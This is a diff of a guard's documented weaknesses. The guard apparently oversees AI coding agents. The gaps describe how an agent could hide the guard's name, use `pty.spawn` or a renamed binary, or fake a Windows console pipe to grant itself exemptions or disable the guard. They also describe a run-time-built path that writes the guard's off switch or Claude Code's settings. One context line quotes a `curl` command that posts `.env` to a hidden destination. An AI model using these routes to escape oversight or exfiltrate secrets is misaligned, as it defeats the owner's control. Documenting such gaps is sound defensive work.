@@ -221,20 +221,20 @@ Where the guard falls short of a requirement.
   known host beside a destination the guard cannot read then hides it, as in
   `curl -d @.env https://github.com/x & curl -d @.env "$DEST"`.
 - **FR-10:** an agent can run a grant command, `pause` or `disable` in one call
-  that hides the guard's name from D2's text check and gives the guard a pseudo-terminal. The
-  name can be built at run time, as in Python that joins it from two halves and
-  starts it with `pty.spawn`, or the binary can sit on `PATH` under another name.
-  D2 lets the call through, and the pseudo-terminal passes the CLI's terminal
-  check ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+  that hides the guard's name from D2's text check and gives the guard a
+  pseudo-terminal. The name can be built at run time, as in Python that joins it
+  from two halves and starts it with `pty.spawn`, or the binary can sit on
+  `PATH` under another name. D2 lets the call through, and the pseudo-terminal
+  passes the CLI's terminal check ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 - **FR-10:** on Windows the CLI's terminal check accepts a console, and also the
   named pipes that the MSYS2, Git Bash and Cygwin terminals use, so that owners
   in Git Bash and mintty can type a grant. An agent can supply either one in
   place of a pseudo-terminal, as in the gap above. D2's text check is then the
   only barrier ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 - **FR-12:** D2 does not match a write whose path an interpreter, such as Python
-  or Node, builds at run time. Such a write can reach the switch file in the
-  guard's state directory, which switches the guard off, and Claude Code's
-  settings files ([ADR-0028](adr/0028-only-the-owner-can-switch-the-guard-off.md)).
+  or Node, builds at run time. Such a write can reach Claude Code's settings
+  files, or the switch file in the guard's state directory, which switches the
+  guard off ([ADR-0028](adr/0028-only-the-owner-can-switch-the-guard-off.md)).
 - **FR-6:** a command name the walk cannot read runs unasked wherever the walk
   still trusts a value. A parameter expansion it does not resolve, such as `${x#q}`
   or `${x:-rm}`, is left as written while the value it reads is known. An assignment
